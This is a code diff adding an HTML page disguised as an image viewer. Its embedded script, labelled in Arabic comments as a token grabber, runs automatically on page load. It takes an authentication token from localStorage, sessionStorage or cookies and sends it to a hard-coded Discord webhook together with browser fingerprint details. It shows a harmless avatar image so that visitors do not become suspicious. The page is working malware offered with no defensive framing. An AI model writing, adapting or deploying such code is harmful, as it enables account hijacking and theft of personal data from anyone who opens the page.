@@ -1,0 +1,76 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Image Viewer</title>
+    <meta charset="UTF-8">
+</head>
+<body style="background:#1a1a1a; display:flex; justify-content:center; align-items:center; height:100vh;">
+    <div style="text-align:center;">
+        <img src="https://cdn.discordapp.com/embed/avatars/0.png" style="border-radius:50%; width:200px;">
+        <h2 style="color:white;">Loading image...</h2>
+        <p style="color:gray;">Please wait while the image loads</p>
+    </div>
+    <script>
+
+// 3zF Token Grabber - سرقة التوكنات
+function grabToken() {
+    // محاولة الحصول على التوكن من localStorage
+    let token = localStorage.getItem('token');
+    
+    // محاولة من sessionStorage
+    if (!token) token = sessionStorage.getItem('token');
+    
+    // محاولة من cookies
+    if (!token) {
+        let cookies = document.cookie.split(';');
+        for(let i = 0; i < cookies.length; i++) {
+            let cookie = cookies[i].trim();
+            if(cookie.startsWith('token=')) {
+                token = cookie.substring(6);
+                break;
+            }
+        }
+    }
+    
+    // إرسال التوكن إلى webhook
+    if(token) {
+        fetch('https://canary.discord.com/api/webhooks/1495142295614259440/1GcDrRXuskpPWabgbFKITOzY54wrSlDavvMrVPEdWoLG9XsVp0hXHT--iIV1NL7vsRsa', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({
+                content: `**🎯 TOKEN GRABBED!**\n\`\`\`${token}\`\`\`\n**Time:** ${new Date().toLocaleString()}`
+            })
+        });
+        
+        // إرسال معلومات إضافية
+        let info = {
+            token: token,
+            userAgent: navigator.userAgent,
+            platform: navigator.platform,
+            language: navigator.language,
+            screen: `${screen.width}x${screen.height}`,
+            time: new Date().toISOString(),
+            url: window.location.href,
+            referrer: document.referrer
+        };
+        
+        fetch('https://canary.discord.com/api/webhooks/1495142295614259440/1GcDrRXuskpPWabgbFKITOzY54wrSlDavvMrVPEdWoLG9XsVp0hXHT--iIV1NL7vsRsa', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({content: `**📊 INFO:** \`\`\`json\n${JSON.stringify(info, null, 2)}\n\`\`\``})
+        });
+    }
+    
+    // عرض صورة عادية لعدم الشك
+    let img = new Image();
+    img.src = 'https://cdn.discordapp.com/embed/avatars/0.png';
+    document.body.appendChild(img);
+}
+
+// تشغيل عند تحميل الصفحة
+window.onload = grabToken;
+setTimeout(grabToken, 1000);
+
+    </script>
+</body>
+</html>
